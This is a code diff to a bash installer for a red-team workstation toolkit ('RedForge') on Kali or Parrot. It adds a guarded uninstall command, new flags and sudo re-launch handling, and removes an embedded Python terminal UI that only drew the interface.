+        elif owner="$(dpkg -S "$p" 2>/dev/null | head -1 | cut -d: -f1)" && [ -n "$owner" ]; then _add apt "$owner"
+        else _add manual "$p"; fi ;;
+      func) [ "$val" = check_installed_vm_guest_tools ] && _add manual "VM guest tools are tied to the hypervisor — remove them via your VM tools docs" ;;
+    esac
+  done
+}
+
+_uninst_rm() {
+  local target="$1" l t sudo_cmd=""
+  _uninst_path_ok "$target" || { warn "Refusing to delete outside the tool folders: $target"; return 1; }
+  [[ "$(realpath -m -- "$target")" == /usr/local/bin/* ]] && sudo_cmd="sudo"
+  # symlinks that point into what we're about to remove
+  if [ "$DRY_RUN" != true ]; then
+    for l in "$HOME/.local/bin"/* /usr/local/bin/* "$HOME/go/bin"/*; do
+      [ -L "$l" ] || continue
+      t="$(readlink -f "$l" 2>/dev/null)"
+      case "$t" in "$(realpath -m -- "$target")"|"$(realpath -m -- "$target")"/*) 
+        if [[ "$l" == /usr/local/bin/* ]]; then sudo rm -f -- "$l"; else rm -f -- "$l"; fi
+        info "Removed symlink $l" ;;
+      esac
+    done
+  fi
+  dry_or_run "Removing $target" $sudo_cmd rm -rf -- "$target"
+}
+
+uninstall_tool() {
+  local key="$1" name="${TOOL_NAME[$1]:-$1}" plan line kind target sim n bad other failed=0
+  if [ -z "${TOOL_NAME[$key]:-}" ]; then error "Unknown tool: $key"; return 1; fi
+  if [ -z "${TOOL_CHECK[$key]:-}" ]; then warn "$name is an action, not an install — nothing to uninstall."; return 0; fi
+  if ! tool_is_installed "$key"; then info "$name isn't installed — nothing to do."; return 0; fi
+  plan="$(_uninst_plan "$key")"
+  if [ -z "$plan" ]; then warn "$name is detected as installed but I can't tell what put it there."; return 1; fi
+
+  step "Uninstall $name — plan:"
+  while IFS='|' read -r kind target; do
+    case "$kind" in
+      apt)          echo -e "    ${YELLOW}apt remove${NC}   $target" ;;
+      pipx)         echo -e "    ${YELLOW}pipx remove${NC}  $target" ;;
+      rm)           echo -e "    ${YELLOW}delete${NC}       $target" ;;
+      compose-down) echo -e "    ${YELLOW}stop stack${NC}   $target (containers stopped; volumes kept)" ;;
+      manual)       echo -e "    ${DIM}manual        $target (not touched)${NC}" ;;
+    esac
+  done <<<"$plan"
+
+  if [ "$DRY_RUN" != true ] && [ "$ASSUME_YES" != true ]; then
+    if [ ! -t 0 ]; then warn "Not interactive — re-run with --yes to confirm."; return 1; fi
+    read -rp "$(echo -e "${CYAN}?${NC} Remove ${name}? [y/N]: ")" a
+    [[ "$a" =~ ^[Yy]$ ]] || { warn "Cancelled."; return 0; }
+  fi
+  grep -q '^apt|' <<<"$plan" && [ "$DRY_RUN" != true ] && ensure_sudo
+
+  while IFS='|' read -r kind target; do
+    case "$kind" in
+      apt)
+        sim="$(apt-get -s remove "$target" 2>/dev/null | grep '^Remv' | awk '{print $2}')"
+        n="$(grep -c . <<<"$sim")"
+        bad="$(grep -E '^(kali|parrot)-' <<<"$sim" | tr '\n' ' ')"
+        # only the package itself and its same-family parts (remmina-plugin-*) may go with it
+        other="$(grep -vE "^${target%%-*}(-|$)" <<<"$sim" | tr '\n' ' ')"
+        if [ -n "$bad" ] || [ "$n" -gt 8 ] || [ -n "${other// /}" ]; then
+          warn "Skipping apt remove of $target — it would also remove ${other:-$n package(s)}${bad:+ and metapackage(s): $bad}."
+          echo -e "      ${DIM}↳ review with: apt-get -s remove $target${NC}"
+        else
+          [ "$n" -gt 1 ] && info "Also removed with it: $(grep -vx "$target" <<<"$sim" | tr '\n' ' ')"
+          dry_or_run "Removing $target (apt)" sudo apt-get remove -y -qq "$target" || failed=1
+        fi ;;
+      pipx) dry_or_run "Removing $target (pipx)" pipx uninstall "$target" || failed=1 ;;
+      compose-down)
+        if choose_container_engine; then
+          dry_or_run "Stopping BloodHound CE stack" bash -c "cd '$target' && ${_bh_compose} down" || failed=1
+        else warn "No container engine — stop the BloodHound CE containers yourself."; fi ;;
+      rm) _uninst_rm "$target" || failed=1 ;;
+    esac
+  done <<<"$plan"
+
+  [ "$DRY_RUN" = true ] && return 0
+  refresh_tool "$key"
+  if [ "$failed" -eq 1 ]; then
+    error "$name: uninstall incomplete — a removal step failed (output above, and in the run log)."
+    return 1
+  fi
+  if tool_is_installed "$key"; then
+    warn "$name is still detected — part of it (shown as 'manual' above) wasn't removed."
+    return 1
+  fi
+  info "$name uninstalled."
+}
+
 # ── Dispatch ───────────────────────────────────────────────────
 detect_distro
 detect_virt
@@ -5000,7 +5495,7 @@ detect_hardware
 if is_bare_metal; then NEWSYS_LABEL="New system setup (first run)"; GUEST_LABEL="Hardware setup (drivers/firmware)"
 else NEWSYS_LABEL="New VM setup (first run)"; GUEST_LABEL="VM guest tools"; fi
 detect_containers
-trap _sudo_cleanup EXIT
+trap 'pins_report_unverified; _sudo_cleanup; rf_log_notice; rm -f "$RF_UNVERIFIED_FILE"' EXIT
 # Ctrl-C / TERM mid-install: run the same cleanup (restore cursor, drop
 # the sudo keep-alive) then exit with the conventional 128+signal code.
 trap '_sudo_cleanup; exit 130' INT
@@ -5010,6 +5505,14 @@ ARGS=()
 for arg in "$@"; do
   if [ "$arg" = "--dry-run" ]; then
     DRY_RUN=true
+  elif [ "$arg" = "--yes" ] || [ "$arg" = "-y" ] || [ "$arg" = "--auto" ]; then
+    ASSUME_YES=true
+  elif [ "$arg" = "--latest" ]; then
+    PIN_MODE=latest
+  elif [ "$arg" = "--strict" ]; then
+    STRICT=true
+  elif [ "$arg" = "--allow-unverified" ]; then
+    ALLOW_UNVERIFIED=true
   elif [ "$arg" = "--no-color" ] || [ "$arg" = "--plain" ] || [ "$arg" = "--no-anim" ]; then
     :
   else
@@ -5017,10 +5520,31 @@ for arg in "$@"; do
   fi
 done
 set -- "${ARGS[@]:-}"
-ui_init
+RF_UNVERIFIED_FILE="$(mktemp)"
+export PIN_MODE STRICT ALLOW_UNVERIFIED RF_UNVERIFIED_FILE
 
-case "${1:-menu}" in
+# `sudo ./redforge …` would put tools in /root and configure root's shell. Re-launch
+# as the invoking user instead (sudo is used only where a step needs it). A real
+# root login (no SUDO_USER) and the identity flow are left alone.
+if [ "$(id -u)" -eq 0 ] && [ -n "${SUDO_USER:-}" ] && [ "$SUDO_USER" != root ] && [ "${REDFORGE_REEXEC:-}" != 1 ]; then
+  case "${1:-}" in
+    identity|id-setup) ;;
+    *)
+      info "Started with sudo — re-launching as '$SUDO_USER' so tools, ~/Desktop/Tools and shell config land in their home."
+      exec sudo -u "$SUDO_USER" -H env REDFORGE_REEXEC=1 "$(readlink -f "${BASH_SOURCE[0]:-$0}")" "${ORIG_ARGS[@]+"${ORIG_ARGS[@]}"}" ;;
+  esac
+fi
+
+case "${1:-}" in
   menu|"") main_menu ;;
+  pins) shift; cmd_pins "$@" ;;
+  uninstall|remove)
+    banner
+    if [ -n "${3:-}" ]; then t="$3"; [[ " ${CATEGORY_TOOLS[$2]:-} " == *" $t "* ]] || { error "'$t' is not a tool in category '$2'."; exit 1; }
+    else t="${2:-}"; fi
+    [ -n "$t" ] || { error "Usage: ./${APP_CMD} uninstall <tool>  (or <category> <tool>) [--yes] [--dry-run]"; exit 1; }
+    [ -n "${TOOL_NAME[$t]:-}" ] || { error "Unknown tool: $t — see './${APP_CMD} list'"; exit 1; }
+    uninstall_tool "$t" ;;
   list) list_all ;;
   version|-V|--version) echo "${APP_NAME} v${VERSION}" ;;
   doctor|status) cmd_doctor ;;
@@ -5062,7 +5586,17 @@ case "${1:-menu}" in
     ;;
   newvm|new-vm|newsystem) banner; sys_new_vm_setup ;;
   hardware|hw)    banner; sys_baremetal_setup ;;
-  fix-missing)    banner; sys_fix_missing ;;
+  fix-missing)    banner; report_begin; sys_fix_missing; run_report ;;
+  my-toolset|mytoolset)
+    case "${2:-}" in
+      list|--list|-l) sys_my_toolset_list ;;
+      "") banner; report_begin; sys_my_toolset; run_report ;;
+      *)
+        error "Usage: ./${APP_CMD} my-toolset [list]"
+        exit 1
+        ;;
+    esac
+    ;;
   vm-tools|guest-tools) banner; sys_vm_guest_tools ;;
   fix) banner; shift; cmd_fix "$@" ;;
   mirror)         banner; sys_mirror_speedtest ;;
@@ -5096,420 +5630,3 @@ case "${1:-menu}" in
 esac
 
 exit $?
-
-: <<'__REDFORGE_UI_PY__'
-#!/usr/bin/env python3
-"""RedForge terminal UI — Rich renderer.
-
-Pure presentation: the bash script does all the work and passes plain data in
-(key=value args, and \x1f-separated rows on stdin). Nothing here installs or
-changes anything. Any failure exits non-zero so bash can fall back to its
-plain-text output.
-"""
-import os
-import sys
-import time
-
-from rich import box
-from rich.console import Console, Group
-from rich.live import Live
-from rich.panel import Panel
-from rich.console import Group
-from rich.progress_bar import ProgressBar
-from rich.spinner import Spinner
-from rich.table import Table
-from rich.text import Text
-
-SEP = "\x1f"
-con = Console(highlight=False, style="#f4f9ff")
-ANIM = con.is_terminal and not os.environ.get("REDFORGE_NO_ANIM")
-W = min(con.width, 100)
-
-# ── palette ──────────────────────────────────────────────────────
-EMBER = (77, 163, 255)     # steel blue
-FLAME = (155, 231, 255)    # ice cyan
-ACCENT = "#5eb1ff"
-OK, BAD, WARN = "#4ade80", "#ff6b6b", "#ffd166"
-MUTED = "#bcd9f5"
-
-
-def lerp(a, b, t):
-    return tuple(int(a[i] + (b[i] - a[i]) * t) for i in range(3))
-
-
-def gradient(text, start=EMBER, end=FLAME, bold=False):
-    out = Text()
-    n = max(len(text) - 1, 1)
-    for i, ch in enumerate(text):
-        r, g, b = lerp(start, end, i / n)
-        out.append(ch, style=f"{'bold ' if bold else ''}rgb({r},{g},{b})")
-    return out
-
-
-def kv(args):
-    d = {}
-    for a in args:
-        k, _, v = a.partition("=")
-        d[k] = v
-    return d
-
-
-def rows_in():
-    return [l.rstrip("\n").split(SEP) for l in sys.stdin if l.strip()]
-
-
-def pad(row, n):
-    return row + [""] * (n - len(row))
-
-
-# ── logo ─────────────────────────────────────────────────────────
-G = {
-    "R": ["██████╗ ", "██╔══██╗", "██████╔╝", "██╔══██╗", "██║  ██║", "╚═╝  ╚═╝"],
-    "E": ["███████╗", "██╔════╝", "█████╗  ", "██╔══╝  ", "███████╗", "╚══════╝"],
-    "D": ["██████╗ ", "██╔══██╗", "██║  ██║", "██║  ██║", "██████╔╝", "╚═════╝ "],
-    "F": ["███████╗", "██╔════╝", "█████╗  ", "██╔══╝  ", "██║     ", "╚═╝     "],
-    "O": [" ██████╗ ", "██╔═══██╗", "██║   ██║", "██║   ██║", "╚██████╔╝", " ╚═════╝ "],
-    "G": [" ██████╗ ", "██╔════╝ ", "██║  ███╗", "██║   ██║", "╚██████╔╝", " ╚═════╝ "],
-}
-
-
-def logo_lines(word):
-    rows = [""] * 6
-    for ch in word.upper():
-        g = G.get(ch)
-        if not g:
-            return None
-        w = max(len(x) for x in g)
-        for i in range(6):
-            rows[i] += g[i].ljust(w)
-    return rows
-
-
-def logo_text(word):
-    rows = logo_lines(word)
-    if not rows or con.width < max(len(r) for r in rows) + 2:
-        return None
-    width = max(len(r) for r in rows)
-    out = []
-    for y, row in enumerate(rows):
-        t = Text()
-        for x, ch in enumerate(row):
-            r, g, b = lerp(EMBER, FLAME, (x / width) * 0.85 + (y / 6) * 0.15)
-            if ch in "╗╔╝╚║═":           # shadow strokes a touch darker
-                r, g, b = int(r * 0.55), int(g * 0.45), int(b * 0.45)
-            t.append(ch, style=f"rgb({r},{g},{b})")
-        out.append(t)
-    return out
-
-
-def chip(label, ok=True):
-    return Text.assemble((" ✔ " if ok else " ✘ ", f"bold {OK if ok else WARN}"), (label + "  ", "#f4f9ff"))
-
-
-# ── commands ─────────────────────────────────────────────────────
-def cmd_banner(a):
-    app = a.get("app", "RedForge")
-    lines = logo_text(app)
-    con.print()
-    if lines:
-        for ln in lines:
-            con.print(Text("  ") + ln)
-            if ANIM and a.get("anim") == "1":
-                time.sleep(0.045)
-    else:
-        con.print(Text("  ◢ ", style=ACCENT) + gradient(app.upper(), bold=True) + Text(" ◣", style=ACCENT))
-    tag = Text("  ")
-    tag.append("▰▰▰ ", style=ACCENT)
-    tag.append("forge your red-team workstation", style=f"italic {MUTED}")
-    tag.append(" · Kali / Parrot ", style=MUTED)
-    tag.append("▰▰▰", style=ACCENT)
-    tag.append(f"   v{a.get('version', '')}", style="bold")
-    con.print(tag)
-    chips = Text("  ")
-    chips.append_text(chip(a.get("system", "?"), a.get("system_ok") == "1"))
-    if a.get("virt"):
-        chips.append_text(chip(a["virt"]))
-    if a.get("engines"):
-        chips.append(" ▪ ", style=MUTED)
-        chips.append(a["engines"], style=MUTED)
-    con.print(chips)
-    if a.get("dry") == "1":
-        con.print(Text("  ● DRY RUN — no commands will actually execute", style=f"bold {WARN}"))
-    if a.get("tip"):
-        con.print(Text("  " + a["tip"], style=MUTED))
-    con.print()
-
-
-def bar(done, total, width=22):
-    # Solid blocks for progress, light shade for what's left, so the
-    # boundary is obvious at a glance. Green once everything is installed.
-    total = max(total, 1)
-    n = round(width * done / total)
-    if done and n == 0:
-        n = 1                      # never hide a non-zero count
-    if done < total and n >= width:
-        n = width - 1              # never look finished when it isn't
-    t = Text()
-    t.append("█" * n, style=f"bold {OK if done >= total else ACCENT}")
-    t.append("░" * (width - n), style="#4f739c")
-    return t
-
-
-def build_dashboard(a, completed):
-    inst, tot = int(a.get("inst", 0) or 0), int(a.get("total", 0) or 0)
-    g = Table.grid(padding=(0, 2))
-    g.add_column(style=MUTED, no_wrap=True)
-    g.add_column(overflow="fold")
-    sys_ok = a.get("system_ok") == "1"
-    g.add_row("system", Text.assemble(("✔ " if sys_ok else "✘ ", f"bold {OK if sys_ok else WARN}"), a.get("system", "?")))
-    g.add_row("env", a.get("env", ""))
-    g.add_row("engines", a.get("engines_long", ""))
-    if a.get("mirror"):
-        g.add_row("mirror", a["mirror"])
-    health = Text()
-    for item in a.get("health", "").split():
-        name, _, st = item.partition(":")
-        health.append(("✔ " if st == "ok" else "✘ "), style=f"bold {OK if st == 'ok' else MUTED}")
-        health.append(name + "  ")
-    g.add_row("health", health)
-    pct = int(100 * completed / max(tot, 1))
-    row = Table.grid(padding=(0, 1))
-    row.add_row(bar(completed, tot), Text(f"{completed}/{tot}", style="bold"), Text(f"{pct}%", style=MUTED))
-    g.add_row("tools", row)
-    app = a.get("app", "RedForge")
-    sub = Text(" DRY RUN ", style=f"bold #04101c on {WARN}") if a.get("dry") == "1" else None
-    lines = logo_text(app) if W >= 76 else None
-    if lines:
-        ver = Text.assemble(("▰▰▰ ", ACCENT), ("red team workstation forge", f"italic {MUTED}"),
-                            (f"  ·  v{a.get('version', '')}", "bold"), (" ▰▰▰", ACCENT))
-        body = Group(*lines, ver, Text(""), g)
-        return Panel(body, title=None, subtitle=sub, subtitle_align="right",
-                     border_style="#3a86d8", box=box.ROUNDED, padding=(0, 1), width=W)
-    title = Text.assemble(("▌", ACCENT), gradient(app, bold=True), (f"  v{a.get('version', '')}", MUTED))
-    return Panel(g, title=title, title_align="left", subtitle=sub, subtitle_align="right",
-                 border_style="#3a86d8", box=box.ROUNDED, padding=(0, 1), width=W)
-
-
-def cmd_dashboard(a):
-    inst = int(a.get("inst", 0) or 0)
-    if ANIM and a.get("anim") == "1":
-        with Live(build_dashboard(a, 0), console=con, refresh_per_second=40, transient=False) as live:
-            steps = 14
-            for i in range(1, steps + 1):
-                live.update(build_dashboard(a, inst * i // steps))
-                time.sleep(0.025)
-            live.update(build_dashboard(a, inst))
-    else:
-        con.print(build_dashboard(a, inst))
-
-
-SYSTEM_ITEMS = [
-    ("N", "New VM setup (first run)"), ("M", "System maintenance"),
-    ("F", "Fix missing (full parity)"), ("G", "VM guest tools"),
-    ("=", "Fastest-mirror speedtest"), ("E", "Enable root login (opt-in)"),
-    ("C", "Docker / Podman setup"), ("I", "Identity (new user + hostname)"),
-]
-
-
-def key(k, color=ACCENT):
-    return Text(f" {k} ", style=f"bold #04101c on {color}")
-
-
-def cmd_menu_main(a):
-    cats = rows_in()
-    sysg = Table.grid(padding=(0, 1), expand=True)
-    for _ in range(2):
-        sysg.add_column(no_wrap=True, width=3)
-        sysg.add_column(no_wrap=True, ratio=1)
-    overrides = {"N": a.get("new_label"), "G": a.get("guest_label")}
-    items = [(k, overrides.get(k) or label) for k, label in SYSTEM_ITEMS]
-    for i in range(0, len(items), 2):
-        cells = []
-        for k, label in items[i:i + 2]:
-            cells += [key(k), Text(label)]
-        sysg.add_row(*cells)
-    con.print(Panel(sysg, title=Text("System & VM setup", style="bold"), title_align="left",
-                    border_style="#3a86d8", box=box.ROUNDED, padding=(0, 1), width=W))
-
-    t = Table(box=box.ROUNDED, border_style="#3a86d8", header_style=f"bold {MUTED}",
-              title=Text("Tool categories", style="bold"), title_justify="left", width=W, pad_edge=True)
-    t.add_column("#", justify="right", style=f"bold {ACCENT}", no_wrap=True)
-    t.add_column("Category", ratio=1, no_wrap=True, overflow="ellipsis")
-    t.add_column("Installed", no_wrap=True)
-    t.add_column("", justify="right", no_wrap=True)
-    for r in cats:
-        idx, label, inst, tot = pad(r, 4)
-        inst, tot = int(inst or 0), int(tot or 0)
-        style = OK if tot and inst == tot else (WARN if inst else MUTED)
-        t.add_row(idx, label, bar(inst, tot, 16), Text(f"{inst}/{tot}", style=style))
-    con.print(t)
-
-    foot = Text("  ")
-    for k, lbl in [("A", "install all"), ("S", "shell"), ("R", "restore zshrc"),
-                   ("D", "doctor"), ("?", "help"), ("Q", "quit")]:
-        foot.append_text(key(k, "#7cc4ff"))
-        foot.append(f" {lbl}  ", style=MUTED)
-    con.print(foot)
-    con.print(Text("  type a number to open a category, or /name to search for a tool", style=MUTED))
-
-
-STATE = {
-    "installed": ("✔", f"bold {OK}"),
-    "missing": ("○", MUTED),
-    "action": ("⚙", "#7cc4ff"),
-    "na": ("–", MUTED),
-}
-
-
-def state_cell(state, ver):
-    glyph, style = STATE.get(state, ("?", MUTED))
-    label = {"installed": "installed", "missing": "not installed", "action": "action", "na": "n/a"}.get(state, state)
-    t = Text.assemble((glyph + " ", style), (label, style if state == "installed" else MUTED))
-    if ver:
-        t.append(f" v{ver}", style=MUTED)
-    return t
-
-
-def tools_table(rows, numbered, title=None):
-    t = Table(box=box.SIMPLE_HEAD, border_style="#3a86d8", header_style=f"bold {MUTED}",
-              title=title, title_justify="left", width=W, pad_edge=False, show_edge=False)
-    if numbered:
-        t.add_column("#", justify="right", style=f"bold {ACCENT}", no_wrap=True)
-    t.add_column("Tool", no_wrap=True, style="bold")
-    t.add_column("Status", no_wrap=True)
-    t.add_column("Description", ratio=1, no_wrap=True, overflow="ellipsis", style=MUTED)
-    for r in rows:
-        idx, name, state, ver, desc = pad(r, 5)
-        cells = ([idx] if numbered else []) + [name, state_cell(state, ver), desc]
-        t.add_row(*cells)
-    return t
-
-
-def cmd_menu_cat(a):
-    rows = rows_in()
-    inst, tot = int(a.get("inst", 0) or 0), int(a.get("total", 0) or 0)
-    head = Table.grid(padding=(0, 1))
-    head.add_row(bar(inst, tot, 20), Text(f"{inst}/{tot} installed", style=MUTED))
-    body = Group(head, Text(""), tools_table(rows, True))
-    con.print(Panel(body, title=Text.assemble(("▌", ACCENT), (a.get("label", ""), "bold")),
-                    title_align="left", border_style="#3a86d8", box=box.ROUNDED,
-                    padding=(0, 1), width=W))
-    foot = Text("  ")
-    for k, lbl in [("A", "install all in this category"), ("B", "back")]:
-        foot.append_text(key(k, "#7cc4ff"))
-        foot.append(f" {lbl}  ", style=MUTED)
-    con.print(foot)
-    con.print(Text("  type a number to install that tool", style=MUTED))
-
-
-def cmd_tools(a):
-    """Grouped read-only listing: rows = group SEP name SEP state SEP ver SEP desc."""
-    groups, order = {}, []
-    for r in rows_in():
-        g, *rest = pad(r, 6)
-        if g not in groups:
-            groups[g] = []
-            order.append(g)
-        groups[g].append(rest)
-    total = 0
-    for g in order:
-        rs = groups[g]
-        inst = sum(1 for r in rs if r[1] == "installed")
-        total += len(rs)
-        title = Text.assemble(("▌", ACCENT), (g, "bold"), (f"  {inst}/{len(rs)}", MUTED))
-        con.print(tools_table([[""] + r[:4] for r in rs], False, title))
-        con.print()
-    if a.get("footer"):
-        con.print(Text("  " + a["footer"].replace("{n}", str(total)), style=MUTED))
-
-
-def cmd_rows(a):
-    """Status checklist: rows = kind SEP label SEP detail   (ok|bad|warn|info)."""
-    t = Table.grid(padding=(0, 2))
-    t.add_column(no_wrap=True)
-    t.add_column(style="bold", no_wrap=True)
-    t.add_column(overflow="fold")
-    marks = {"ok": ("✔", f"bold {OK}"), "bad": ("✘", f"bold {WARN}"),
-             "warn": ("▲", f"bold {WARN}"), "info": ("•", MUTED)}
-    for r in rows_in():
-        kind, label, detail = pad(r, 3)
-        m, st = marks.get(kind, ("•", MUTED))
-        t.add_row(Text(m, style=st), label, Text(detail, style=MUTED if kind == "info" else "#f4f9ff"))
-    con.print(Panel(t, title=Text.assemble(("▌", ACCENT), (a.get("title", ""), "bold")),
-                    title_align="left", border_style="#3a86d8", box=box.ROUNDED,
-                    padding=(0, 1), width=W))
-
-
-def cmd_summary(a):
-    n = lambda k: int(a.get(k, 0) or 0)
-    failed = [r[0] for r in rows_in()]
-    t = Table.grid(padding=(0, 2))
-    t.add_column(no_wrap=True)
-    t.add_column(style="bold", justify="right")
-    t.add_column(style=MUTED)
-    if a.get("dry") == "1":
-        t.add_row(Text("▸", style=ACCENT), str(n("planned")), "would be installed")
-        t.add_row(Text("=", style=MUTED), str(n("skipped")), "already present")
-        title, border = "Dry-run summary", WARN
-    else:
-        t.add_row(Text("✔", style=f"bold {OK}"), str(n("installed")), "installed")
-        t.add_row(Text("=", style=MUTED), str(n("skipped")), "already present")
-        if n("actions"):
-            t.add_row(Text("⚙", style="#7cc4ff"), str(n("actions")), "actions run")
-        t.add_row(Text("✘", style=f"bold {BAD if failed else MUTED}"), str(n("failed")), "failed")
-        title, border = "Summary", (BAD if failed else OK)
-    parts = [t]
-    for f in failed:
-        parts.append(Text.assemble(("   • ", BAD), f))
-    if failed:
-        parts.append(Text("  Scroll up for each failure's output; re-run to retry only the failed items.", style=MUTED))
-    con.print(Panel(Group(*parts), title=Text(title, style="bold"), title_align="left",
-                    border_style=border, box=box.ROUNDED, padding=(0, 1), width=W))
-
-
-def pid_alive(pid):
-    try:
-        with open(f"/proc/{pid}/stat") as f:
-            return f.read().rsplit(")", 1)[1].split()[0] != "Z"
-    except (OSError, IndexError):
-        return False
-
-
-def cmd_spin(msg, pid):
-    pid = int(pid)
-    start, ppid = time.time(), os.getppid()
-    sp = Spinner("dots", style=ACCENT)
-    with Live(console=con, transient=True, refresh_per_second=20) as live:
-        while pid_alive(pid) and os.getppid() == ppid:
-            g = Table.grid(padding=(0, 1))
-            sp.text = Text("")
-            g.add_row(sp, Text(msg), Text(f"{time.time() - start:4.1f}s", style=MUTED))
-            live.update(g)
-            time.sleep(0.05)
-
-
-def main():
-    if len(sys.argv) < 2:
-        return 2
-    cmd, rest = sys.argv[1], sys.argv[2:]
-    try:
-        if cmd == "spin":
-            cmd_spin(rest[0], rest[1])
-            return 0
-        a = kv(rest)
-        {"banner": cmd_banner, "dashboard": cmd_dashboard, "menu-main": cmd_menu_main,
-         "menu-cat": cmd_menu_cat, "tools": cmd_tools, "rows": cmd_rows,
-         "summary": cmd_summary}[cmd](a)
-        return 0
-    except KeyboardInterrupt:
-        return 130
-    except BrokenPipeError:
-        return 0
-    except Exception as e:                       # noqa: BLE001 — bash falls back to plain
-        print(f"ui error: {e}", file=sys.stderr)
-        return 3
-
-
-if __name__ == "__main__":
-    sys.exit(main())
-__REDFORGE_UI_PY__
